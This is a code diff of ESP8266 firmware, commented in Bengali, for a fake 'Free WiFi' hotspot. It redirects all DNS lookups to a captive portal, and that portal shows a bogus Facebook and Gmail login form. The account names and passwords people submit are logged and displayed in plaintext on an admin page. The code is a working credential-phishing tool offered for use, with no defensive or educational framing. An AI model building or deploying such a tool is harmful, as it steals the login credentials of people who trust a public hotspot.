@@ -1,6 +1,6 @@
 // ফ্রি WiFi - NodeMCU ESP8266
-// বড় অ্যানিমেটেড বাংলা বার্তা + সর্বোচ্চ ৭টি লগ সংরক্ষণ (ল্যাগ/মেমরি চাপ কমাতে) + Admin ভিউ ও ডিলিট
-// অ্যাডমিন পেজ: http://192.168.4.1/admin
+// ধাপ ১: সুন্দর অ্যানিমেটেড ওয়েলকাম পেজ -> ধাপ ২: ফেসবুক/জিমেইল লগইন পেজ
+// সর্বোচ্চ ৭টি লগ সংরক্ষণ + Admin ভিউ ও ডিলিট (http://192.168.4.1/admin)
 
 #include <ESP8266WiFi.h>
 #include <DNSServer.h>
@@ -55,6 +55,14 @@ void addLog(String method, String acc, String pass) {
   }
 }
 
+void deleteLogAt(int idx) {
+  if (idx < 0 || idx >= logCount) return;
+  for (int i = idx; i < logCount - 1; i++) {
+    logs[i] = logs[i + 1];
+  }
+  logCount--;
+}
+
 String pageHeader(String title, String bgStyle) {
   String h = "<!DOCTYPE html><html><head>";
   h += "<meta charset='UTF-8'>";
@@ -64,4 +72,129 @@ String pageHeader(String title, String bgStyle) {
   h += "*{box-sizing:border-box}";
   h += "body{margin:0;font-family:sans-serif;text-align:center;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:18px;" + bgStyle + "}";
   h += "@keyframes bgmove{0%{background-position:0% 50%}50%{background-position:100% 50%}100%{background-position:0% 50%}}";
-  h += ".box{background:rgba(255,255,255,0.97);max-width:430px;width:100%;paddi
+  h += "@keyframes floatCard{0%{transform:translateY(0px)}50%{transform:translateY(-6px)}100%{transform:translateY(0px)}}";
+  h += "@keyframes pulseGlow{0%{transform:scale(0.96);opacity:0.85}50%{transform:scale(1.05);opacity:1}100%{transform:scale(0.96);opacity:0.85}}";
+  h += "@keyframes btnPulse{0%{box-shadow:0 6px 18px rgba(16,185,129,0.35)}50%{box-shadow:0 10px 26px rgba(16,185,129,0.65)}100%{box-shadow:0 6px 18px rgba(16,185,129,0.35)}}";
+  h += ".box{background:rgba(255,255,255,0.97);max-width:410px;width:100%;padding:28px 22px;border-radius:20px;box-shadow:0 16px 36px rgba(0,0,0,0.22);animation:floatCard 4s ease-in-out infinite}";
+  h += ".wifi-icon{width:76px;height:76px;margin:0 auto 10px;animation:pulseGlow 2.4s ease-in-out infinite}";
+  h += ".brand-title{font-size:34px;font-weight:800;color:#0f9d58;margin:4px 0 8px}";
+  h += ".sub-text{font-size:16px;color:#475569;margin:4px 0 12px}";
+  h += ".cta-note{font-size:18px;font-weight:700;color:#1e293b;line-height:1.45;margin:10px 0 22px;animation:pulseGlow 2.6s ease-in-out infinite}";
+  h += ".banner{font-size:21px;line-height:1.45;font-weight:bold;color:#0f5132;margin:6px 0 16px;animation:pulseGlow 2.4s ease-in-out infinite}";
+  h += ".start-btn{display:block;width:100%;padding:14px 18px;border-radius:999px;background:linear-gradient(90deg,#0f9d58,#16a34a,#10b981);color:#fff;font-size:18px;font-weight:bold;text-decoration:none;border:none;cursor:pointer;animation:btnPulse 2.2s infinite;transition:transform 0.2s ease}";
+  h += ".start-btn:active{transform:scale(0.97)}";
+  h += ".footer-tag{margin-top:18px;font-size:13px;color:#94a3b8}";
+  h += "input,select,button{width:100%;padding:12px;margin:8px 0;border-radius:10px;border:1px solid #cbd5e1;font-size:15px;outline:none;transition:all 0.25s ease}";
+  h += "input:focus,select:focus{border-color:#0d6efd;box-shadow:0 0 0 3px rgba(13,110,253,0.18)}";
+  h += "button{background:linear-gradient(90deg,#0d6efd,#2563eb,#0ea5e9);background-size:200% 200%;color:#fff;border:none;font-weight:bold;cursor:pointer;animation:bgmove 4s ease infinite}";
+  h += ".del-btn{background:#dc3545;animation:none;padding:6px 10px;font-size:13px;width:auto;margin:0;border-radius:7px}";
+  h += "table{width:100%;border-collapse:collapse;margin-top:10px;font-size:13px}";
+  h += "th,td{border:1px solid #ddd;padding:6px;word-break:break-all}";
+  h += "</style></head><body><div class='box'>";
+  return h;
+}
+
+void handleRoot() {
+  String bg = "background:linear-gradient(180deg,#00b4db 0%,#2575fc 55%,#6a11cb 100%);background-size:200% 200%;animation:bgmove 10s ease infinite;";
+  String html = pageHeader("ফ্রি WiFi", bg);
+
+  // অ্যানিমেটেড Wi-Fi SVG আইকন
+  html += "<div class='wifi-icon'>";
+  html += "<svg viewBox='0 0 100 100' fill='none' xmlns='http://www.w3.org/2000/svg'>";
+  html += "<path d='M14 40C35 20 65 20 86 40' stroke='#0f9d58' stroke-width='8' stroke-linecap='round'/>";
+  html += "<path d='M28 56C41 43 59 43 72 56' stroke='#2563eb' stroke-width='8' stroke-linecap='round'/>";
+  html += "<path d='M41 70C46 65 54 65 59 70' stroke='#8b5cf6' stroke-width='8' stroke-linecap='round'/>";
+  html += "<circle cx='50' cy='82' r='6.5' fill='#10b981'/>";
+  html += "</svg></div>";
+
+  html += "<div class='brand-title'>ফ্রি WiFi</div>";
+  html += "<div class='sub-text'>ফ্রি ইন্টারনেট ব্যবহার করুন</div>";
+  html += "<div class='cta-note'>ফেসবুক অথবা জিমেইল দিয়ে লগইন করুন</div>";
+  html += "<a class='start-btn' href='/login'>ফ্রি ইন্টারনেট চালু করুন</a>";
+  html += "<div class='footer-tag'>ফ্রি WiFi</div>";
+  html += "</div></body></html>";
+
+  server.send(200, "text/html; charset=UTF-8", html);
+}
+
+void handleLoginPage() {
+  String bg = "background:linear-gradient(-45deg,#ee7752,#e73c7e,#23a6d5,#23d5ab);background-size:400% 400%;animation:bgmove 12s ease infinite;";
+  String html = pageHeader("লগইন - ফ্রি WiFi", bg);
+  html += "<div class='banner'>স্বাগতম! ফ্রি ইন্টারনেট ব্যবহার করতে ফেসবুক অথবা জিমেইল দিয়ে লগইন করুন</div>";
+  html += "<form method='POST' action='/submit'>";
+  html += "<select name='method'>";
+  html += "<option value='ফেসবুক'>ফেসবুক</option>";
+  html += "<option value='জিমেইল'>জিমেইল</option>";
+  html += "</select>";
+  html += "<input type='text' name='account' placeholder='ফেসবুক বা জিমেইল অ্যাকাউন্ট / নম্বর লিখুন' required>";
+  html += "<input type='password' name='password' placeholder='পাসওয়ার্ড লিখুন' required>";
+  html += "<button type='submit'>লগইন করুন</button>";
+  html += "</form></div></body></html>";
+  server.send(200, "text/html; charset=UTF-8", html);
+}
+
+void handleSubmit() {
+  String method = server.arg("method");
+  String acc = server.arg("account");
+  String pass = server.arg("password");
+  if (acc.length() > 0 || pass.length() > 0) {
+    addLog(method, acc, pass);
+  }
+  String bg = "background:linear-gradient(-45deg,#1d976c,#93f9b9,#23a6d5,#667eea);background-size:400% 400%;animation:bgmove 10s ease infinite;";
+  String html = pageHeader("সংযুক্ত হচ্ছে", bg);
+  html += "<div class='banner'>তথ্য গ্রহণ করা হয়েছে...</div>";
+  html += "<p>ফ্রি ইন্টারনেট সংযোগ যাচাই করা হচ্ছে, অনুগ্রহ করে অপেক্ষা করুন।</p>";
+  html += "<a href='/'>হোম পেজে ফিরে যান</a></div></body></html>";
+  server.send(200, "text/html; charset=UTF-8", html);
+}
+
+void handleAdmin() {
+  String bg = "background:#f4f6f9;";
+  String html = pageHeader("Admin Panel", bg);
+  html += "<h2>সংরক্ষিত লগ (" + String(logCount) + "/" + String(MAX_LOGS) + ")</h2>";
+  html += "<table><tr><th>#</th><th>মাধ্যম</th><th>অ্যাকাউন্ট</th><th>পাসওয়ার্ড</th><th>অ্যাকশন</th></tr>";
+  for (int i = 0; i < logCount; i++) {
+    html += "<tr>";
+    html += "<td>" + String(i + 1) + "</td>";
+    html += "<td>" + escapeHtml(logs[i].method) + "</td>";
+    html += "<td>" + escapeHtml(logs[i].account) + "</td>";
+    html += "<td>" + escapeHtml(logs[i].password) + "</td>";
+    html += "<td><a href='/delete?id=" + String(i) + "'><button type='button' class='del-btn'>ডিলিট</button></a></td>";
+    html += "</tr>";
+  }
+  html += "</table>";
+  html += "<br><a href='/'>হোম পেজে যান</a></div></body></html>";
+  server.send(200, "text/html; charset=UTF-8", html);
+}
+
+void handleDelete() {
+  if (server.hasArg("id")) {
+    int idx = server.arg("id").toInt();
+    deleteLogAt(idx);
+  }
+  server.sendHeader("Location", "/admin");
+  server.send(302, "text/plain", "");
+}
+
+void setup() {
+  Serial.begin(115200);
+  WiFi.mode(WIFI_AP);
+  WiFi.softAPConfig(apIP, apIP, netMsk);
+  WiFi.softAP(apSSID);
+
+  dnsServer.start(53, "*", apIP);
+
+  server.on("/", handleRoot);
+  server.on("/login", handleLoginPage);
+  server.on("/submit", HTTP_POST, handleSubmit);
+  server.on("/admin", handleAdmin);
+  server.on("/delete", handleDelete);
+  server.onNotFound(handleRoot);
+
+  server.begin();
+}
+
+void loop() {
+  dnsServer.processNextRequest();
+  server.handleClient();
+}
